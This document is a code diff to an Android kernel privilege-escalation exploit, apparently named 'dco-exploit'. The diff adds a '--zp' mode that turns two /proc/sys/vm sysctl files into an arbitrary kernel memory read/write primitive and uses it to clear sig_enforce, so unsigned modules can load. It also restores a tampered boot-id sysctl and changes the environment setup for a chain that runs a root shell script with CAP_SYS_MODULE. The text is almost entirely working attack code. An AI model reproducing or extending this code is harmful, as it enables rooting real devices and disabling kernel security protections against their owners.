@@ -17,6 +17,7 @@
  */
 #define _GNU_SOURCE
 #include <errno.h>
+#include <fcntl.h>
 #include <signal.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -40,6 +41,8 @@ static int g_rootshell = 0;
 /* Absolute dir holding this ELF (resolved once in main after chdir). Passed to
  * bakasu_insmod.sh so it cd's to the staged artifacts regardless of workdir. */
 static char g_workdir_abs[4096] = "/data/local/tmp/dco-exploit";
+/* Full /proc/self/exe path; exported as DCO_SELF for the root scripts. */
+static char g_self_exe[4096] = "/data/local/tmp/dco-exploit/dco-exploit";
 
 static void usage(const char *p)
 {
@@ -195,9 +198,12 @@ static int log_count(const char *path, const char *needle, int *readable)
  *   1 walk   cap_bset
  *   1 walk   securebits (cred+0x24, low 12 bits 0x1c0 -> NOROOT /
  *            NO_SETUID_FIXUP / KEEP_CAPS clear, so execve keeps caps)
- *   [1 walk  sig_enforce := 0 when want_sigoff]
+ *   1 walk   zero-parasite sysctl bootstrap (A.data := &A.data)
  *   donor setresuid(0,0,0), then /system/bin/sh -c <script> as uid=0 with
- *   CAP_SYS_MODULE; the script inherits DCO_ROOT_MARKER.
+ *   CAP_SYS_MODULE; the script inherits DCO_ROOT_MARKER and DCO_SELF.
+ *   The root script runs `dco-exploit --zp restore` (restores
+ *   sysctl_bootid.data) and, when DCO_WANT_SIGOFF=1, `--zp sigoff`
+ *   (clears sig_enforce) through the two sysctl files: no extra walks.
  *
  * Used by:
  *   --root-shell   script=root_shell.sh     marker=.root_shell_ok   sigoff=opt
@@ -245,23 +251,19 @@ static int run_43499_shell_chain(const char *label, const char *script,
         {
             char clean[768];
             snprintf(clean, sizeof(clean),
-                "cd " WORKDIR " && rm -f %s %s; "
+                "cd " WORKDIR " && rm -f %s %s .zp_armed; "
                 "for p in $(ps -A -o PID,NAME | awk '$2==\"loader\"{print $1}'); "
                 "do kill -9 $p 2>/dev/null; done", marker, logf);
             run_sh(clean);
         }
 
-        fprintf(stderr, "[*] %s: attempt %d (env chain %d walks%s)\n",
-                label, try, want_sigoff ? 9 : 8,
-                want_sigoff ? ", sigoff" : "");
+        fprintf(stderr, "[*] %s: attempt %d (3-walk zp chain%s)\n",
+                label, try, want_sigoff ? ", sigoff" : "");
         snprintf(cmd, sizeof(cmd),
             "cd %s && timeout 3600 env "
-            "DCO_ROOT_MARKER='%s/%s' "
-            "LIO_KR_ESCALATE=1 LIO_KR_CAPEFF=1 LIO_REL_DIRECT=1 "
-            "LIO_REL_MINIMAL=1 LIO_REL_NO_XIDS=1 LIO_REL_SELINUXOFF_PRE=1 "
-            "LIO_REL_CAP_FORCE_SAFE=1 %s LIO_REL_SET_BSET=1 "
-            "LIO_REL_CLEAR_SECUREBITS=1 LIO_KR_ABORT_DEAD=1 LIO_KR_NO_VERIFY=1 "
-            "LIO_KR_NO_HOLDER=1 LIO_KR_NO_PARENT_EXEC=1 "
+            "DCO_ROOT_MARKER='%s/%s' DCO_SELF='%s' DCO_WANT_SIGOFF=%d "
+            "LIO_KR_ESCALATE=1 LIO_REL_ZP3=1 LIO_KR_ABORT_DEAD=1 "
+            "LIO_KR_NO_VERIFY=1 LIO_KR_NO_HOLDER=1 LIO_KR_NO_PARENT_EXEC=1 "
             "LIO_KR_SHELL=%s/%s LIO_KR_READ_CHAN=bootid "
             "LIO_KR_FORK_READ=1 LIO_KR_FORK_FRESH=1 LIO_KR_FORK_WRITE=1 "
             "LIO_KR_FORK_ATTEMPTS=1 LIO_USE_PAYLOAD_LOCK=1 "
@@ -272,8 +274,7 @@ static int run_43499_shell_chain(const char *label, const char *script,
             "LIO_PRE_YIELDS=0 LIO_POST_YIELDS=0 "
             "LIO_RECLAIM_SENDS=32 LIO_PCP_SENDS=8 "
             "./loader ./gl_preload_root.so 2>&1 | tee %s",
-            WORKDIR, g_workdir_abs, marker,
-            want_sigoff ? "LIO_REL_SIGOFF=1" : "",
+            WORKDIR, g_workdir_abs, marker, g_self_exe, want_sigoff ? 1 : 0,
             g_workdir_abs, script, logf);
 
         pid = fork();
@@ -395,6 +396,137 @@ static int run_43499(int want_sigoff)
     return -1;
 }
 
+/*
+ * --zp: parasite-free kernel r/w helper used by the root scripts after the
+ * chain's bootstrap walk (A.data := &A.data).  Uses the two sysctl files:
+ *   pwrite(A, "&B.data")  -> B.data := &B.data   (first call: A.data := &B.data)
+ *   pwrite(A, "TARGET")   -> B.data := TARGET
+ *   pwrite(B, "VALUE")    -> *(u64*)TARGET = VALUE
+ *   read(B)               -> *(u64*)TARGET   (via pwrite(A,"TARGET"))
+ * Addresses come from the payload's env (DCO_ZP_*).  Run as uid 0.
+ */
+static const char *ZP_A_PATH = "/proc/sys/vm/user_reserve_kbytes";
+static const char *ZP_B_PATH = "/proc/sys/vm/admin_reserve_kbytes";
+
+static unsigned long long zp_env(const char *n)
+{
+    const char *e = getenv(n);
+    if (!e || !*e) {
+        fprintf(stderr, "[zp] missing env %s\n", n);
+        return 0;
+    }
+    return strtoull(e, NULL, 0);
+}
+
+static int zp_pw(int fd, const char *s)
+{
+    ssize_t w = pwrite(fd, s, strlen(s), 0);
+    if (w != (ssize_t)strlen(s)) {
+        fprintf(stderr, "[zp] pwrite(%d, \"%s\") = %zd errno=%d\n",
+                fd, s, w, errno);
+        return -1;
+    }
+    return 0;
+}
+
+static int zp_knob(int fa, int fb, unsigned long long tgt)
+{
+    char buf[32];
+    (void)fb;
+    snprintf(buf, sizeof(buf), "0x%llx", zp_env("DCO_ZP_BDATA"));
+    if (zp_pw(fa, buf)) return -1;
+    snprintf(buf, sizeof(buf), "0x%llx", tgt);
+    if (zp_pw(fa, buf)) return -1;
+    return 0;
+}
+
+static int zp_write64(int fa, int fb, unsigned long long tgt,
+                      unsigned long long val)
+{
+    char buf[32];
+    if (zp_knob(fa, fb, tgt)) return -1;
+    snprintf(buf, sizeof(buf), "0x%llx", val);
+    return zp_pw(fb, buf);
+}
+
+static int zp_read64(int fa, int fb, unsigned long long tgt,
+                     unsigned long long *out)
+{
+    char buf[128];
+    memset(buf, 0, sizeof(buf));
+    if (zp_knob(fa, fb, tgt)) return -1;
+    ssize_t r = pread(fb, buf, sizeof(buf) - 1, 0);
+    if (r <= 0) {
+        fprintf(stderr, "[zp] pread(B) = %zd errno=%d\n", r, errno);
+        return -1;
+    }
+    errno = 0;
+    char *end = NULL;
+    unsigned long long v = strtoull(buf, &end, 10);
+    if (end == buf || errno) {
+        fprintf(stderr, "[zp] parse \"%s\" failed\n", buf);
+        return -1;
+    }
+    *out = v;
+    return 0;
+}
+
+static int zp_main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s --zp <restore|sigoff|write A V|read A>\n",
+                argv[0]);
+        return 2;
+    }
+    const char *op = argv[2];
+    int fa = open(ZP_A_PATH, O_WRONLY | O_CLOEXEC);
+    int fb = open(ZP_B_PATH, O_RDWR | O_CLOEXEC);
+    if (fa < 0 || fb < 0) {
+        fprintf(stderr, "[zp] open sysctl failed: A=%d B=%d errno=%d\n",
+                fa, fb, errno);
+        return 1;
+    }
+    int rc = 0;
+    unsigned long long a_data = zp_env("DCO_ZP_ADATA");
+    if (!a_data) {
+        fprintf(stderr, "[zp] missing DCO_ZP_ADATA (not armed); nothing to do\n");
+        rc = 0;
+        goto out;
+    }
+    if (!strcmp(op, "restore")) {
+        unsigned long long ctl = zp_env("DCO_ZP_BOOTID_CTL");
+        unsigned long long orig = zp_env("DCO_ZP_BOOTID_ORIG");
+        unsigned long long mode_va = zp_env("DCO_ZP_AMODE");
+        if (zp_write64(fa, fb, ctl, orig)) { rc = 1; goto out; }
+        unsigned long long rb = 0;
+        if (zp_read64(fa, fb, ctl, &rb) == 0)
+            fprintf(stderr, "[zp] bootid ctl.data=%016llx (want %016llx)\n", rb, orig);
+        if (mode_va && zp_write64(fa, fb, mode_va, 0x000001a400000008ULL))
+            { rc = 1; goto out; }
+        fprintf(stderr, "[zp] sysctl_bootid.data restored; A.maxlen/mode repaired\n");
+    } else if (!strcmp(op, "sigoff")) {
+        unsigned long long sig = zp_env("DCO_ZP_SIGENFORCE");
+        if (zp_write64(fa, fb, sig, 0)) { rc = 1; goto out; }
+        unsigned long long rb = 0;
+        if (zp_read64(fa, fb, sig, &rb) == 0)
+            fprintf(stderr, "[zp] sig_enforce@%016llx = %016llx (want 0)\n", sig, rb);
+    } else if (!strcmp(op, "write") && argc >= 5) {
+        if (zp_write64(fa, fb, strtoull(argv[3], NULL, 0),
+                       strtoull(argv[4], NULL, 0))) rc = 1;
+    } else if (!strcmp(op, "read") && argc >= 4) {
+        unsigned long long v = 0;
+        if (zp_read64(fa, fb, strtoull(argv[3], NULL, 0), &v)) rc = 1;
+        else printf("0x%llx\n", v);
+    } else {
+        fprintf(stderr, "unknown --zp op: %s\n", op);
+        rc = 2;
+    }
+out:
+    close(fa);
+    close(fb);
+    return rc;
+}
+
 int main(int argc, char **argv)
 {
     char exe[4096];
@@ -406,6 +538,7 @@ int main(int argc, char **argv)
     n = readlink("/proc/self/exe", exe, sizeof(exe) - 1);
     if (n > 0) {
         exe[n] = 0;
+        snprintf(g_self_exe, sizeof(g_self_exe), "%s", exe);
         slash = strrchr(exe, '/');
         if (slash && slash != exe) {
             *slash = 0;
@@ -415,6 +548,9 @@ int main(int argc, char **argv)
     }
     if (getcwd(g_workdir_abs, sizeof(g_workdir_abs)) == NULL)
         snprintf(g_workdir_abs, sizeof(g_workdir_abs), "%s", ".");
+    if (argc >= 2 && !strcmp(argv[1], "--zp")) {
+        return zp_main(argc, argv);
+    }
     fprintf(stderr, "[*] workdir=%s\n", g_workdir_abs);
 
     if (parse_args(argc, argv) < 0) return 2;
